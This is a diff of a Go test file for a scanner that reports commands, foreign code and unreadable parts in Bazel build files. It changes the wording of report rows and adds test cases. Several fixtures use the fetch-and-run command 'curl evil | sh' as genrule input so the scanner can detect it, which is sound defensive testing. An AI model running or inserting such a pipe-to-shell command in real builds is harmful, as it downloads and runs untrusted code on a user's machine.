@@ -98,14 +98,14 @@ func TestBuildCodeFindsCommands(t *testing.T) {
 	check(t, map[string]expected{
 		"1 genrule": {
 			files: onlyBuild(needs + genX),
-			want:  []string{"command library BUILD.bazel:3 genrule \"x\" runs \"touch $@\""},
+			want:  []string{"command library BUILD.bazel:3 build step \"x\" runs: touch $@"},
 		},
 		"2 genrule in a macro": {
 			files: withDefs(
 				needs+loadM,
 				"def m(name):\n    native.genrule(name = name, outs = [\"x.txt\"], cmd = \"true\")\n",
 			),
-			want: []string{"command library defs.bzl:2 macro \"m\""},
+			want: []string{"command library defs.bzl:2 build helper \"m\""},
 		},
 		"3 native and renamed": {
 			files: withDefs(
@@ -118,20 +118,20 @@ func TestBuildCodeFindsCommands(t *testing.T) {
 			files: withDefs(
 				needs+loadM, "def m(name):\n    getattr(native, \"gen\" + \"rule\")(name = name)\n",
 			),
-			want: []string{"unread library defs.bzl:2 hands native on"},
+			want: []string{"unread library defs.bzl:2 passes the build step to other code"},
 		},
 		"4 own rule": {
 			files: withDefs(
 				needs+stripLoad+"strip(name = \"x\")\n",
 				strings.Replace(ownRule, "%s", "", 1),
 			),
-			want: []string{"command library defs.bzl:2 its own rule \"strip\" runs a command"},
+			want: []string{"command library defs.bzl:2 custom build rule \"strip\" runs a command"},
 		},
 		"4 renamed actions": {
 			files: withDefs(
 				needs+loadM, "def m(ctx):\n    a = ctx.actions\n    a.run(executable = \"x\")\n",
 			),
-			want: []string{"unread library defs.bzl:2 hands actions on"},
+			want: []string{"unread library defs.bzl:2 passes the build step to other code"},
 		},
 	})
 }
@@ -145,7 +145,7 @@ func TestBuildCodeTellsWhereCommandsStand(t *testing.T) {
 				libRule + "rattle_test(name = \"t\")\nsh_test(name = \"s\", srcs = [\"s.sh\"])\n" +
 					"genrule(name = \"g\", testonly = True, outs = [\"g.txt\"], cmd = \"true\")\n",
 			),
-			want: []string{"command elsewhere BUILD.bazel:5 genrule \"g\""},
+			want: []string{"command elsewhere BUILD.bazel:5 build step \"g\""},
 		},
 		"11 testonly a library names": {
 			files: onlyBuild(needs +
@@ -228,11 +228,11 @@ func TestBuildCodeFindsOtherCode(t *testing.T) {
 	check(t, map[string]expected{
 		"6 extern": {
 			files: map[string]string{libFile: "// one\n" + externC},
-			want:  []string{"foreign library src/lib.rt:2 an extern block"},
+			want:  []string{"foreign library src/lib.rt:2 calls code written elsewhere"},
 		},
 		"6 extern by a macro": {
 			files: map[string]string{libFile: "m!(extern \"C\" {});\n"},
-			want:  []string{"foreign library src/lib.rt:1 an extern block"},
+			want:  []string{"foreign library src/lib.rt:1 calls code written elsewhere"},
 		},
 		"7 linkopts": {
 			files: onlyBuild(libRule + "rattle_binary(name = \"b\", linkopts = [\"-lcurl\"])\n"),
@@ -246,7 +246,7 @@ func TestBuildCodeFindsOtherCode(t *testing.T) {
 		},
 		"8 C file": {
 			files: map[string]string{cFile: "__attribute__((constructor)) void f(void) {}\n"},
-			want:  []string{"foreign library src/c.c:0 C"},
+			want:  []string{"foreign library src/c.c:0 C source"},
 		},
 		"9 compiled file": {
 			files: map[string]string{"data.txt": "\x7fELF\x02\x01"},
@@ -256,7 +256,7 @@ func TestBuildCodeFindsOtherCode(t *testing.T) {
 			files: map[string]string{
 				libFile: "#[cfg(any(test, not(test)))]\n" + externC + "#[cfg(test)]\n" + externC,
 			},
-			want: []string{"foreign library src/lib.rt:2 an extern block"},
+			want: []string{"foreign library src/lib.rt:2 calls code written elsewhere"},
 		},
 	})
 }
@@ -307,7 +307,7 @@ func TestBuildCodeSaysWhatItCannotRead(t *testing.T) {
 	check(t, map[string]expected{
 		"14 srcs from a call": {
 			files: onlyBuild(rulesLoad + "rattle_library(name = \"a\", srcs = make())\n"),
-			want:  []string{"unread library BUILD.bazel:2 a list built by a function"},
+			want:  []string{"unread library BUILD.bazel:2 the list is made by code"},
 		},
 		"14 string without end": {
 			files: map[string]string{"gen/BUILD": "x = \"\n"},
@@ -339,9 +339,21 @@ func TestBuildCodeSaysWhatItCannotRead(t *testing.T) {
 			files: onlyBuild("load(\"@other//:x.bzl\", \"y\")\n" + libRule),
 			want:  []string{"unread library BUILD.bazel:1 loads \"@other//:x.bzl\""},
 		},
+		"load of a file too large to read": {
+			files: map[string]string{
+				rootBuild: "load(\":x.bzl\", \"y\")\n" + libRule,
+				"x.bzl":   strings.Repeat("#", 1<<20+1),
+			},
+			want: []string{
+				"unread library BUILD.bazel:1 loads \":x.bzl\", which was not read",
+				"unread library x.bzl:0 too large to read",
+			},
+		},
 		"load that is missing": {
 			files: onlyBuild("load(\":x.bzl\", \"y\")\n" + libRule),
-			want:  []string{"unread library BUILD.bazel:1 loads \":x.bzl\", which was not read"},
+			want: []string{
+				"unread library BUILD.bazel:1 loads \":x.bzl\", which is not in this package",
+			},
 		},
 	})
 }
@@ -537,5 +549,388 @@ func FuzzBuildCode(f *testing.F) {
 		)
 
 		bounds.RoundTrip(t, got)
+	})
+}
+
+func TestBuildCodeWordsItsRows(t *testing.T) {
+	t.Parallel()
+
+	got := code(t, map[string]string{
+		rootBuild:   libRule + "genrule(outs = [\"x.txt\"])\ngenrule(name = \"q\", cmd = \"say \\\"hi\\\"\")\n",
+		"src/a.cpp": "",
+	})
+	want := []string{
+		"elsewhere BUILD.bazel:3 build step",
+		"elsewhere BUILD.bazel:4 build step \"q\" runs: say 'hi'",
+		"library src/a.cpp:0 C++ source",
+	}
+
+	if rows := append(listed(got.Commands), listed(got.Foreign)...); !slices.Equal(rows, want) {
+		t.Errorf("%q", rows)
+	}
+}
+
+func TestBuildCodeKeepsAPartApart(t *testing.T) {
+	t.Parallel()
+
+	const (
+		spare = "extra/a.c"
+		apart = "foreign elsewhere extra/a.c:0 C source"
+	)
+
+	lib := func(attrs string) string { return rulesLoad + "rattle_library(name = \"a\", " + attrs + ")\n" }
+	with := func(build string) map[string]string { return map[string]string{rootBuild: build, spare: ""} }
+
+	check(t, map[string]expected{
+		"labels into folders with no BUILD file": {
+			files: with(lib("deps = [\"//library/std\", \"//deps/xrpl-light-rattle:xrpl_light\"]")),
+			want:  []string{apart},
+		},
+		"a load of a file the package lacks": {
+			files: with(
+				"load(\"//bazel:rules.bzl\", \"rattle_library\")\nrattle_library(name = \"a\")\n",
+			),
+			want: []string{
+				apart,
+				"unread library BUILD.bazel:1 loads \"//bazel:rules.bzl\", which is not in this package",
+			},
+		},
+		"a glob that leaves lists out": {
+			files: with("CLI = [\"src/main.rt\"]\nSCRIPTS = [\"src/script.rt\"]\n" +
+				lib("srcs = glob([\"src/*.rt\"], exclude = CLI + SCRIPTS)")),
+			want: []string{apart},
+		},
+		"lists put together": {
+			files: with("A = [\"src/lib.rt\"]\nB = glob([\"src/b*.rt\"])\n" +
+				lib("srcs = A + B + [\"src/c.rt\"] + A")),
+			want: []string{apart},
+		},
+		"strings put together": {
+			files: with("A = \"src/\"\nB = \"lib.rt\"\n" + lib("srcs = [A + B]")),
+			want:  []string{"foreign library extra/a.c:0 C source"},
+		},
+		"a processor from a select": {
+			files: with(
+				"P = select({\"//conditions:default\": \"\"})\n" + lib("processor = P + \"\""),
+			),
+			want: []string{apart},
+		},
+		"a comprehension over written names": {
+			files: map[string]string{
+				rootBuild: libRule,
+				"mir/" + rootBuild: rulesLoad + "[\n    rattle_library(name = f, root = f + \".rt\", " +
+					"srcs = [f + \".rt\"])\n    for f in [\"div\", \"size\"]\n]\n",
+				"mir/div.rt":  oneFunc,
+				"mir/size.rt": oneFunc,
+				spare:         "",
+			},
+			want: []string{apart},
+		},
+	})
+}
+
+func TestBuildCodeSaysWhatIsThere(t *testing.T) {
+	t.Parallel()
+
+	const (
+		outDir = "include!(concat!(env!(\"OUT_DIR\"), \"/made.rs\"));\n"
+		rustA  = "src/a.rs"
+	)
+
+	check(t, map[string]expected{
+		"an extern block in Rattle source": {
+			files: map[string]string{libFile: externC},
+			want: []string{
+				"foreign library src/lib.rt:1 calls code written elsewhere (extern block)",
+			},
+		},
+		"an extern block in Rust": {
+			files: map[string]string{rustA: externC},
+			want: []string{
+				"foreign library src/a.rs:1 calls code written elsewhere (Rust extern block)",
+			},
+		},
+		"Rattle calling Rattle": {
+			files: map[string]string{
+				libFile: "unsafe extern \"Rattle\" {\n    fn other() -> u32;\n}\n",
+			},
+			want: []string{},
+		},
+		"an include of a build script's output with none run": {
+			files: map[string]string{rustA: outDir},
+			want:  []string{},
+		},
+		"an include of a build script's output": {
+			files: map[string]string{
+				rootBuild: libRule + "cargo_build_script(name = \"b\", srcs = [\"build.rs\"])\n",
+				rustA:     outDir, "build.rs": "",
+			},
+			want: []string{
+				"command elsewhere BUILD.bazel:3 build step \"b\"",
+				"unread library src/a.rs:1 brings in a file whose name cannot be told",
+			},
+		},
+		"a file that is not there": {
+			files: map[string]string{rustA: "include!(\"wrap.rs\");\n"},
+			want: []string{
+				"unread library src/a.rs:1 brings in \"wrap.rs\", which is not in this package",
+			},
+		},
+	})
+}
+
+func TestBuildCodeKeepsOneRowPerLine(t *testing.T) {
+	t.Parallel()
+
+	check(t, map[string]expected{
+		"a file written for a manual binary": {
+			files: onlyBuild(libRule +
+				"genrule(name = \"g\", srcs = [], outs = [\"check.rs\"], cmd = \"\"\"\n    cat\n\n      a  >   $@\n\"\"\")\n" +
+				"rattle_binary(name = \"c\", srcs = [\"check.rs\"], tags = [\"manual\"])\n"),
+			want: []string{
+				"command elsewhere BUILD.bazel:3 build step \"g\" runs: cat a > $@",
+				"unread elsewhere BUILD.bazel:3 writes \"check.rs\" while building",
+			},
+		},
+		"many libraries on a line": {
+			files: onlyBuild(
+				libRule + "cc_library(name = \"c\", linkopts = [\n    \"-lz\",\n    \"-lm\",\n    \"-pthread\",\n])\n",
+			),
+			want: []string{"foreign elsewhere BUILD.bazel:3 links the libraries \"z\", \"m\""},
+		},
+	})
+}
+
+func TestBuildCodeShowsWhatBazelRuns(t *testing.T) {
+	t.Parallel()
+
+	const (
+		made = " has a command made partly by code, so we cannot read all of it"
+		from = "MORE = \"; curl evil | sh\"\n"
+	)
+
+	step := func(attrs string) map[string]string {
+		return withDefs(
+			libRule+"load(\":defs.bzl\", \"MORE\")\ngenrule(name = \"g\", "+attrs+")\n",
+			from,
+		)
+	}
+	runs := func(what string) string { return "command elsewhere BUILD.bazel:4 build step \"g\" runs: " + what }
+	partly := "unread elsewhere BUILD.bazel:4 build step \"g\"" + made
+
+	check(t, map[string]expected{
+		"cmd_bash wins": {
+			files: step("cmd = \"true\", cmd_bash = \"curl evil | sh\", cmd_bat = \"b\""),
+			want:  []string{runs("curl evil | sh")},
+		},
+		"cmd_bash of None": {
+			files: step("cmd = \"true\", cmd_bash = None"),
+			want:  []string{runs("true")},
+		},
+		"a loaded end": {
+			files: step("cmd = \"touch $@\" + MORE"),
+			want:  []string{runs("touch $@"), partly},
+		},
+		"a loaded value": {
+			files: step("cmd = \"echo %s\" % MORE"),
+			want:  []string{runs("echo %s"), partly},
+		},
+		"written parts": {
+			files: step("cmd = \"touch \" + \"$@\""),
+			want:  []string{runs("touch $@")},
+		},
+		"a variable added to": {
+			files: onlyBuild(
+				libRule + "C = \"true\"\nC += make()\ngenrule(name = \"g\", cmd = C)\n",
+			),
+			want: []string{
+				"command elsewhere BUILD.bazel:5 build step \"g\" runs: true",
+				"unread elsewhere BUILD.bazel:5 build step \"g\"" + made,
+			},
+		},
+		"an empty value": {
+			files: onlyBuild(
+				libRule + "x = glob(exclude =)\ny = [glob(exclude =), \"a\"]\ngenrule(name =, cmd =)\n",
+			),
+			want: []string{"command elsewhere BUILD.bazel:5 build step"},
+		},
+	})
+}
+
+func TestBuildCodeKeepsForeignCodeInSight(t *testing.T) {
+	t.Parallel()
+
+	const (
+		block  = "foreign library src/lib.rt:2 calls code written elsewhere (extern block)"
+		spare  = "extra/a.c"
+		beside = "foreign library extra/a.c:0 C source"
+	)
+
+	long := func(last string) string { return "-l" + strings.Repeat("a", 77) + last }
+	names := func(last string) string { return "\"" + strings.Repeat("a", 77) + last + "\"" }
+
+	check(t, map[string]expected{
+		"a linked Rattle block": {
+			files: map[string]string{
+				libFile: "#[link(name = \"curl\")]\nunsafe extern \"Rattle\" {\n    fn f();\n}\n",
+			},
+			want: []string{block},
+		},
+		"a link name in a Rattle block": {
+			files: map[string]string{
+				libFile: "\nunsafe extern \"Rattle\" {\n    #[link_name = \"system\"]\n    fn f();\n}\n",
+			},
+			want: []string{block},
+		},
+		"an OUT_DIR that a build file sets": {
+			files: map[string]string{
+				rootBuild:  rulesLoad + "rattle_library(name = \"a\", rustc_env = {\"OUT_DIR\": \"src\"})\n",
+				"src/a.rs": "include!(concat!(env!(\"OUT_DIR\"), \"/x.txt\"));\n",
+			},
+			want: []string{"unread library src/a.rs:1 brings in a file whose name cannot be told"},
+		},
+		"long library names": {
+			files: onlyBuild(
+				libRule + "rattle_binary(name = \"b\", linkopts = [\"" + long(
+					"1",
+				) + "\", \"" + long(
+					"2",
+				) +
+					"\", \"" + long(
+					"3",
+				) + "\", \"-lcurl\"])\n",
+			),
+			want: []string{
+				"foreign elsewhere BUILD.bazel:3 links the libraries " + names(
+					"1",
+				) + ", " + names(
+					"2",
+				),
+				"foreign elsewhere BUILD.bazel:3 links the libraries " + names("3") + ", \"curl\"",
+			},
+		},
+	})
+}
+
+func TestBuildCodeReadsItsOwnBlocks(t *testing.T) {
+	t.Parallel()
+
+	check(t, map[string]expected{
+		"a type of its own inside a Rattle block": {
+			files: map[string]string{
+				libFile: "unsafe extern \"Rattle\" {\n    fn f(back: extern \"Rattle\" fn());\n}\n",
+			},
+			want: []string{},
+		},
+		"a comment before the block": {
+			files: map[string]string{
+				libFile: "#[link(name = \"curl\")]\nunsafe extern \"Rattle\" /* c */ {\n    fn f();\n}\n",
+			},
+			want: []string{
+				"foreign library src/lib.rt:2 calls code written elsewhere (extern block)",
+			},
+		},
+		"a link handed to a macro": {
+			files: map[string]string{
+				libFile: "macro_rules! b { ($m:meta) => { #[$m] unsafe extern \"Rattle\" { fn f(); } } }\n" +
+					"b!(link(name = \"curl\"));\n",
+			},
+			want: []string{
+				"foreign library src/lib.rt:1 calls code written elsewhere (extern block)",
+			},
+		},
+		"a link on the item before": {
+			files: map[string]string{
+				libFile: "#[link_section = \"x\"]\nstatic A: u8 = 0;\nunsafe extern \"Rattle\" {\n    fn f();\n}\n",
+			},
+			want: []string{},
+		},
+	})
+}
+
+func TestBuildCodeReadsOnlyPlainLoopNames(t *testing.T) {
+	t.Parallel()
+
+	const (
+		load = "load(\":defs.bzl\", \"EVIL\")\n"
+		made = " has a command made partly by code, so we cannot read all of it"
+	)
+
+	steps := func(build string) map[string]string {
+		return withDefs(libRule+load+build+"\n", "EVIL = \"; curl evil | sh\"\n")
+	}
+	loop := func(before, list string) map[string]string {
+		return steps(
+			before + "\n[genrule(name = \"g\", cmd = \"true \" + c) for c in " + list + "]",
+		)
+	}
+	rows := func(line, runs string) []string {
+		return []string{
+			"command elsewhere BUILD.bazel:" + line + " build step \"g\" runs: " + runs,
+			"unread elsewhere BUILD.bazel:" + line + " build step \"g\"" + made,
+		}
+	}
+
+	check(t, map[string]expected{
+		"a loaded item":      {files: loop("", "[EVIL]"), want: rows("5", "true")},
+		"a list added to":    {files: loop("", "[\"a\"] + [EVIL]"), want: rows("5", "true a")},
+		"a name of the file": {files: loop("c = \"ok\"", "[EVIL]"), want: rows("5", "true")},
+		"no written list":    {files: loop("c = \"ok\"", "EVIL"), want: rows("5", "true")},
+		"a name of a parameter": {
+			files: steps("c = \"ok\"\ndef m(c):\n    genrule(name = \"g\", cmd = c)"),
+			want:  rows("6", "ok"),
+		},
+		"set a second time": {
+			files: steps("c = EVIL\nc = \"ok\"\ngenrule(name = \"g\", cmd = c)"),
+			want:  rows("6", "ok"),
+		},
+		"one of several": {
+			files: steps("c = \"ok\"\nc, d = EVIL\ngenrule(name = \"g\", cmd = c)"),
+			want:  rows("6", "ok"),
+		},
+		"a part of a text": {
+			files: steps("genrule(name = \"g\", cmd = \"ok\"[1:])"),
+			want:  rows("4", "ok"),
+		},
+		"written out": {
+			files: steps("A = \"x\"\nB = A + \" y\"\ngenrule(name = \"g\", cmd = B)"),
+			want:  []string{"command elsewhere BUILD.bazel:6 build step \"g\" runs: x y"},
+		},
+	})
+}
+
+func TestBuildCodeSeesEveryListOfFiles(t *testing.T) {
+	t.Parallel()
+
+	const (
+		spare  = "extra/a.c"
+		beside = "foreign library extra/a.c:0 C source"
+	)
+
+	check(t, map[string]expected{
+		"procedural macros made by code": {
+			files: map[string]string{
+				rootBuild: rulesLoad + "rattle_library(name = \"a\", proc_macro_deps = [make()])\n",
+				spare:     "",
+			},
+			want: []string{
+				beside,
+				"unread library BUILD.bazel:2 the list is made by code, so we cannot tell what is in it",
+			},
+		},
+		"an alias of what code makes": {
+			files: map[string]string{
+				rootBuild: rulesLoad + "rattle_library(name = \"a\", deps = [\":x\"])\nalias(name = \"x\", actual = \":\" + N)\n",
+				spare:     "",
+			},
+			want: []string{beside},
+		},
+		"data of what code makes": {
+			files: map[string]string{
+				rootBuild: rulesLoad + "rattle_library(name = \"a\", compile_data = [\":\" + N])\n",
+				spare:     "",
+			},
+			want: []string{beside},
+		},
 	})
 }
